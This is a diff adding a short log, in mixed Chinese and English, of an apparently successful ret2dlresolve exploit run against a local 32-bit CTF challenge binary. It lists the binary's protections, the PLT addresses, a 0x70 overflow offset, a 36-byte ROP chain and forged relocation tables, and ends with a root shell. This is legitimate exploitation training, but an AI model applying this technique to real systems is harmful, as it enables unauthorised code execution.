@@ -1,0 +1,13 @@
+[*] 保护：RELRO:      Partial RELRO | Stack:      No canary found | NX:         NX enabled | PIE:        No PIE (0x8048000) | Stripped:   No
+[*] read@plt = 0x8048390, write@plt = 0x80483c0, 溢出偏移 = 0x70
+[*] 伪造数据落在 0x804ae00，长度 44 字节
+[*] Loading gadgets for '/work/challenges/ret2dlresolve/32/partial-relro/main_partial_relro_32'
+[*] 第一阶段链长 36 字节：read 到 bss → 触发符号解析
+[x] Starting local process '/work/challenges/ret2dlresolve/32/partial-relro/main_partial_relro_32'
+[+] Starting local process '/work/challenges/ret2dlresolve/32/partial-relro/main_partial_relro_32': pid 9
+[*] 已投递两层 payload：ROP 链 + 伪造的重定位/符号/字符串表
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2dlresolve/32/partial-relro/main_partial_relro_32' (pid 9)
+[✓] shell 取证成功
